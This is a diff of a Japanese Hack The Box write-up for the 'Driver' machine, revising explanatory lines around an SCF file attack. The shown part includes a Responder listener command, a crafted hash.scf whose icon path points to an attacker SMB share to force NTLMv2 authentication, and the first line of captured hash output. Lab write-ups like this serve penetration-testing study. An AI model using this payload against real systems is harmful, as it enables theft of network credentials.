@@ -110,14 +110,13 @@ Nmap done: 1 IP address (1 host up) scanned in 31.72 seconds
 
 "SMB exploit upload"で検索すると、[SMB Share – SCF File Attacks](https://pentestlab.blog/2017/12/13/smb-share-scf-file-attacks/)というページがみつかった。
 
-[responder](https://github.com/SpiderLabs/Responder)はSMB Auth Serverとして動作させることができる？
+[responder](https://github.com/SpiderLabs/Responder)はSMB Auth Serverとして動作させることができる？みたいだ。
 ```text
 $ responder --lm -v -I tun0
 
 ```
 
-
-
+responderを動かしておいて、Box上のサイトからhash.scfをDriverとしてアップロードする。
 ```text
 ┌──(kali㉿kali)-[~/htb/driver]
 └─$ cat hash.scf              
@@ -129,8 +128,8 @@ IconFile=\\10.10.14.2\share\pentestlab.ico
 Command=ToggleDesktop
 
 ```
-Serverを動かしておいて、上記ファイルをサイトからhash.scfをDriverとしてアップロードする。
-hash.scfをアップロードすることで、Box側で自動実行され、responderにAuthが送信される。
+
+hash.scfをアップロードすることで、Box側で自動実行され、responderにBoxのCredentialが送信される。
 
 ```text
 [SMB] NTLMv2 Client   : 10.10.11.106
